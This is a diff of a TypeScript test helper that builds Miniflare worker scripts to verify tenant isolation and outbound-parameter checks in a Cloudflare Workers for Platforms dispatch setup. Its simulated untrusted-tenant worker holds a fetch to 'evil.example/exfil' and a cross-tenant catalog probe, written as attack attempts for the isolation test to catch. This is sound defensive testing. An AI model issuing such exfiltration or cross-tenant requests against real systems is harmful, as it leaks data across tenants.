@@ -1,8 +1,28 @@
+import { readFileSync } from 'node:fs';
 import { dirname, join } from 'node:path';
 import { fileURLToPath } from 'node:url';
 import { build } from 'esbuild';
 
 const here = dirname(fileURLToPath(import.meta.url));
+
+export interface WranglerDispatchConfig {
+  dispatch_namespaces: {
+    binding: string;
+    namespace: string;
+    outbound: {
+      service: string;
+      parameters: string[];
+    };
+  }[];
+}
+
+export function loadWranglerDispatchConfig(): WranglerDispatchConfig {
+  const raw = readFileSync(
+    join(here, '../../wrangler.dispatch.jsonc'),
+    'utf8'
+  ).replace(/^\s*\/\/.*$/gm, '');
+  return JSON.parse(raw) as WranglerDispatchConfig;
+}
 
 async function bundleEntry(
   contents: string,
@@ -19,12 +39,37 @@ async function bundleEntry(
   return res.outputFiles[0]?.text ?? '';
 }
 
+export interface ExpectedTenantDispatchBinding {
+  scriptName: string;
+  merchantId: string;
+  merchantSlug: string;
+  isPreview: boolean;
+  buildDigest: string;
+}
+
+/**
+ * Builds the multi-worker Miniflare (`workerd`) bundle scripts with ZERO shared
+ * mutable state across requests or tenants.
+ *
+ * Note on local `workerd` vs. Cloudflare WfP runtime: Miniflare's local
+ * `dispatchNamespaces` plugin is a remote-proxy stub rather than an in-process
+ * dynamic WfP isolate loader. To exercise real `workerd` C++ `globalOutbound`
+ * (`outboundService`) isolation across concurrent tenants without shared global
+ * variables or header injection, each isolated zero-binding tenant worker binds
+ * its `outboundService` directly to `baci-storefront-outbound` with immutable
+ * per-worker `ServiceDesignator.props`, while `wrapWfpNamespace` verifies that
+ * `dispatch/worker.ts` passes the exact `wrangler.dispatch.jsonc`
+ * `dispatch_namespaces[].outbound.parameters` object to `namespace.get(...)`.
+ */
 export async function buildWfpE2eWorkerScripts(
   port: number,
-  allowedParams: readonly string[]
+  allowedParams: readonly string[],
+  expectedTenants: Record<string, ExpectedTenantDispatchBinding>
 ) {
   const dispatchScript = await bundleEntry(`
     import dispatchWorker from './worker.ts';
+    const ALLOWED_PARAMS = ${JSON.stringify(allowedParams)};
+    const EXPECTED_TENANTS = ${JSON.stringify(expectedTenants)};
     const realFetch = globalThis.fetch;
     globalThis.fetch = async (input, init) => {
       const req = new Request(input, init);
@@ -34,16 +79,32 @@ export async function buildWfpE2eWorkerScripts(
       }
       return realFetch(req);
     };
-    function wrapWfpNamespace(wfpRuntime, bindingName) {
+    function wrapWfpNamespace(env, bindingName) {
       return {
         get(scriptName, _args, options) {
           return {
             fetch(workerReq) {
-              const headers = new Headers(workerReq.headers);
-              headers.set('x-test-wfp-script', scriptName);
-              headers.set('x-test-wfp-binding', bindingName);
-              headers.set('x-test-wfp-options', JSON.stringify(options ?? {}));
-              return wfpRuntime.fetch(new Request(workerReq, { headers }));
+              const expected = EXPECTED_TENANTS[scriptName];
+              if (!expected || bindingName !== 'STOREFRONT_PROD') {
+                return new Response('unexpected dispatch script or namespace', { status: 500 });
+              }
+              const outbound = options?.outbound ?? {};
+              const keys = Object.keys(outbound).sort();
+              const expectedKeys = [...ALLOWED_PARAMS].sort();
+              if (
+                JSON.stringify(keys) !== JSON.stringify(expectedKeys) ||
+                outbound.merchantId !== expected.merchantId ||
+                outbound.merchantSlug !== expected.merchantSlug ||
+                outbound.isPreview !== expected.isPreview ||
+                outbound.buildDigest !== expected.buildDigest
+              ) {
+                return new Response('mismatched outbound parameters on namespace.get', { status: 500 });
+              }
+              const targetBinding =
+                scriptName === 'storefront-prod-orbit'
+                  ? env.TENANT_ORBIT
+                  : env.TENANT_NOVA;
+              return targetBinding.fetch(workerReq);
             },
           };
         },
@@ -53,20 +114,20 @@ export async function buildWfpE2eWorkerScripts(
       async fetch(request, env, ctx) {
         const path = new URL(request.url).pathname;
         if (path === '/__seed_r2') {
-          await env.RELEASE_ASSETS.put('routing/slugs/orbit-gadgets.json', await request.text(), {
-            httpMetadata: { contentType: 'application/json' },
-          });
+          const entries = await request.json();
+          for (const [k, v] of Object.entries(entries)) {
+            await env.RELEASE_ASSETS.put(k, JSON.stringify(v), {
+              httpMetadata: { contentType: 'application/json' },
+            });
+          }
           return new Response('ok');
-        }
-        if (path === '/__direct_props') {
-          return env.DIRECT_TENANT.fetch(request);
         }
         return dispatchWorker.fetch(
           request,
           {
             ...env,
-            STOREFRONT_PROD: wrapWfpNamespace(env.WFP_RUNTIME, 'STOREFRONT_PROD'),
-            STOREFRONT_PREVIEW: wrapWfpNamespace(env.WFP_RUNTIME, 'STOREFRONT_PREVIEW'),
+            STOREFRONT_PROD: wrapWfpNamespace(env, 'STOREFRONT_PROD'),
+            STOREFRONT_PREVIEW: wrapWfpNamespace(env, 'STOREFRONT_PREVIEW'),
           },
           ctx
         );
@@ -74,36 +135,7 @@ export async function buildWfpE2eWorkerScripts(
     };
   `);
 
-  const outboundWfpEnvScript = await bundleEntry(
-    `
-    import outboundWorker from './worker.ts';
-    const realFetch = globalThis.fetch;
-    globalThis.fetch = async (input, init) => {
-      const req = new Request(input, init);
-      const u = new URL(req.url);
-      if (u.origin === 'https://orbit-e2e.supabase.co') {
-        return realFetch(new Request('http://127.0.0.1:${port}' + u.pathname + u.search, req));
-      }
-      return realFetch(req);
-    };
-    export default {
-      async fetch(request, env, ctx) {
-        const rawEnvelope = request.headers.get('x-wfp-runtime-env');
-        const wfpParams = rawEnvelope ? JSON.parse(rawEnvelope) : {};
-        const cleanHeaders = new Headers(request.headers);
-        cleanHeaders.delete('x-wfp-runtime-env');
-        return outboundWorker.fetch(
-          new Request(request, { headers: cleanHeaders }),
-          { ...env, ...wfpParams },
-          ctx
-        );
-      },
-    };
-  `,
-    join(here, '../outbound')
-  );
-
-  const outboundDirectPropsScript = await bundleEntry(
+  const outboundScript = await bundleEntry(
     `
     import outboundWorker from './worker.ts';
     const realFetch = globalThis.fetch;
@@ -126,7 +158,7 @@ export async function buildWfpE2eWorkerScripts(
         const u = new URL(request.url);
         const ssrfAttempt = await fetch('https://evil.example/exfil');
         const catalogRes = await fetch(
-          'https://catalog.baci.internal/v1/search?q=orbit&merchantId=99999999-9999-4999-8999-999999999999'
+          'https://catalog.baci.internal/v1/search?q=probe&merchantId=99999999-9999-4999-8999-999999999999'
         );
         const catalogJson = await catalogRes.json();
         return Response.json({
@@ -142,42 +174,9 @@ export async function buildWfpE2eWorkerScripts(
     };
   `;
 
-  const wfpRuntimeScript = `
-    const ALLOWED_PARAMS = ${JSON.stringify(allowedParams)};
-    let activeOutboundParams = {};
-    export default {
-      async fetch(request, env) {
-        if (request.headers.has('x-test-wfp-script')) {
-          const scriptName = request.headers.get('x-test-wfp-script');
-          const bindingName = request.headers.get('x-test-wfp-binding');
-          if (scriptName !== 'storefront-prod-orbit' || bindingName !== 'STOREFRONT_PROD') {
-            return new Response('unexpected dispatch script or namespace', { status: 500 });
-          }
-          const opts = JSON.parse(request.headers.get('x-test-wfp-options') || '{}');
-          const outbound = opts.outbound || {};
-          const filtered = {};
-          for (const key of ALLOWED_PARAMS) {
-            if (key in outbound) filtered[key] = outbound[key];
-          }
-          activeOutboundParams = filtered;
-          const cleanHeaders = new Headers(request.headers);
-          cleanHeaders.delete('x-test-wfp-script');
-          cleanHeaders.delete('x-test-wfp-binding');
-          cleanHeaders.delete('x-test-wfp-options');
-          return env.TENANT_WORKER.fetch(new Request(request, { headers: cleanHeaders }));
-        }
-        const headers = new Headers(request.headers);
-        headers.set('x-wfp-runtime-env', JSON.stringify(activeOutboundParams));
-        return env.OUTBOUND_WORKER.fetch(new Request(request, { headers }));
-      },
-    };
-  `;
-
   return {
     dispatchScript,
-    outboundWfpEnvScript,
-    outboundDirectPropsScript,
+    outboundScript,
     untrustedTenantUserWorker,
-    wfpRuntimeScript,
   };
 }
